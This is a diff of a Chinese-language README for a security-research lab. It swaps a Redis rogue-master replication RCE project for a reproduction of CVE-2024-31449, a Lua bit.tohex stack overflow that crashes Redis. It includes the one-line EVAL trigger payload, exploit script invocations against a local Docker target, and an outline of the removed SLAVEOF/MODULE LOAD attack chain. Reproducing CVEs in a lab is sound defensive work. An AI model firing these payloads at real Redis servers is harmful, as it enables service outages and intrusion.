@@ -1,68 +1,57 @@
-# Redis 主从复制攻击 (Rogue Redis / Replication RCE) 学习项目
+# CVE-2024-31449 — Redis Lua `bit.tohex` 栈缓冲区溢出
 
-本项目在本地完整复现 Redis 主从复制攻击（Rogue Redis Server 攻击），包含原理研究、Docker 测试环境、自研利用工具与实测验证。**仅供安全研究与防御学习。**
+> 仅供授权安全研究与防御学习。认证后 **DoS**（理论上存在 RCE 可能但极难）。
+
+复现 Redis CVE-2024-31449：Lua `bit.tohex` 函数在第二参数为 `INT32_MIN`（-2147483648）时，取反溢出导致循环次数爆炸，引发栈缓冲区溢出，单条 `EVAL` 命令即可令 Redis 进程 SIGSEGV 崩溃。
+
+## 快速开始
+
+```bash
+# 1. 启动漏洞环境 (Redis 7.2.4)
+bash scripts/start.sh
+
+# 2. 验证环境
+bash scripts/verify.sh
+
+# 3. 触发漏洞 → Redis 崩溃 (DoS)
+python3 src/exploit.py --rhost 127.0.0.1 --rport 6379
+
+# 4. 仅探测不崩溃
+python3 src/exploit.py --rhost 127.0.0.1 --rport 6379 --no-crash
+
+# 5. 停止环境
+bash scripts/stop.sh
+```
 
 ## 目录结构
 
 ```
 .
-├── docs/
-│   ├── 01-research.md     # 攻击原理研究（协议/条件/时序/工具/修复）
-│   ├── 02-env.md          # Docker 主从复制测试环境说明
-│   ├── 03-exploit.md      # 自研利用工具说明（模块/rogue/exploit）
-│   ├── 04-test-log.md     # 本地实测记录（成功 + 失败场景）
-│   └── 05-usage.md        # 使用说明（用法/条件/效果）
-├── modules/
-│   ├── exp.c              # 恶意 Redis 模块源码 (注册 system.exec)
-│   ├── redismodule.h      # Redis 5.0 模块 API 头文件
-│   ├── Makefile           # 编译 exp.so
-│   └── exp.so             # 编译产物 (ELF x86-64)
-├── src/
-│   ├── rogue_server.py    # 最小化 Rogue Redis Server (伪 master)
-│   └── exploit.py         # 攻击编排脚本 (含最小 RESP 客户端)
+├── Dockerfile              # redis:7.2.4-bookworm 漏洞镜像
+├── docker-compose.yml      # 复现环境编排
+├── src/exploit.py          # 利用脚本 (RESP 客户端 + 溢出触发)
 ├── scripts/
-│   ├── start.sh           # 启动环境
-│   ├── stop.sh            # 停止环境
-│   ├── reset.sh           # 重置环境
-│   └── verify.sh          # 验证主从复制状态
-└── docker-compose.yml     # redis-master(目标) + redis-slave(演示)
+│   ├── start.sh            # 启动环境
+│   ├── verify.sh           # 验证 bit 库
+│   └── stop.sh             # 停止环境
+└── docs/
+    └── vuln-analysis.md    # 漏洞深度分析 (信息/成因/危害/利用/修复)
 ```
-
-## 快速开始
-
-```bash
-# 1. 启动 Redis 主从测试环境
-bash scripts/start.sh
-
-# 2. 编译恶意模块
-cd modules && make && cd ..
-
-# 3. 运行攻击 (RCE: 执行 id)
-python3 src/exploit.py --rhost 127.0.0.1 --rport 6380 \
-  --lhost 172.19.0.1 --lbind 0.0.0.0 --lport 21000 \
-  --target-dir /tmp --cmd id
-
-# 4. 停止环境
-bash scripts/stop.sh
-```
-
-## 文档索引
-
-| 想了解 | 看这里 |
-|---|---|
-| 攻击原理、协议、条件、修复 | [docs/01-research.md](docs/01-research.md) |
-| 测试环境拓扑与脚本 | [docs/02-env.md](docs/02-env.md) |
-| 利用工具实现细节 | [docs/03-exploit.md](docs/03-exploit.md) |
-| 实测过程与排坑 | [docs/04-test-log.md](docs/04-test-log.md) |
-| 怎么用、条件、效果 | [docs/05-usage.md](docs/05-usage.md) |
 
 ## 核心要点
 
-- **目标**：Redis 5.0.14，`protected-mode no` + 无密码 + MODULE 命令未禁用（默认可利用形态）。
-- **原理**：`SLAVEOF` 把目标变从节点 → rogue server 在全量同步时把恶意 `.so` 当 RDB 落盘 → `MODULE LOAD` 加载 → `system.exec` RCE。
-- **实测效果**：成功以 redis(uid=999) 用户身份执行任意命令；攻击后自动清理无残留。
-- **失败场景**：目标禁用 `MODULE` 命令时，落盘成功但加载被阻断，利用按预期失败。
+- **漏洞点**：`deps/lua/src/lua_bit.c` 的 `bit_tohex()`，`INT32_MIN` 取反溢出
+- **触发**：`EVAL "return bit.tohex(65535, -2147483648)" 0`
+- **效果**：Redis 进程 SIGSEGV 崩溃（DoS），容器退出码 139
+- **认证要求**：需可执行 `EVAL`（`+@scripting` 或 `+@all`）
+- **RCE**：理论可能，但受限于 hex 字符集 + Stack Canary/ASLR/NX/PIE/RELRO，实战极难
+
+## 相关链接
+
+- 漏洞分析文档：[docs/vuln-analysis.md](docs/vuln-analysis.md)
+- NVD：https://nvd.nist.gov/vuln/detail/CVE-2024-31449
+- 修复 commit：https://github.com/redis/redis/commit/3a2669e8aea6723a7a3fb9daf0ea888435df9191
 
 ## 免责声明
 
-仅用于授权的安全研究、CTF 与防御学习。请勿用于未授权目标。
+仅用于授权安全研究、CTF 与防御学习。请勿用于未授权目标。
